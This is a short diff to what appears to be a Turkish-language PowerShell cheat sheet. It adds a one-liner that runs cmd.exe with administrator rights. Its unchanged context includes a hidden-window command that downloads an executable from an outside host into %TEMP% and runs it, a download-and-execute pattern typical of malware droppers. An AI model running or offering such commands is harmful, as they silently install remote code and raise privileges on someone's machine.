@@ -24,3 +24,7 @@
 + **İndirilen dosyayı çalıştırma (Gizli)**
 
 `powershell -windowstyle hidden (new-object System.Net.WebClient).DownloadFile('http://besimaltinok.com/eskismi','%TEMP%\yenismi.exe'); Start-Process "%TEMP%\yenismi.exe"`
+
++ **Bir uygulamayı Admin yetkisinde çalıştırmak**
+
+`powershell start-process cmd.exe -Verb runAs`
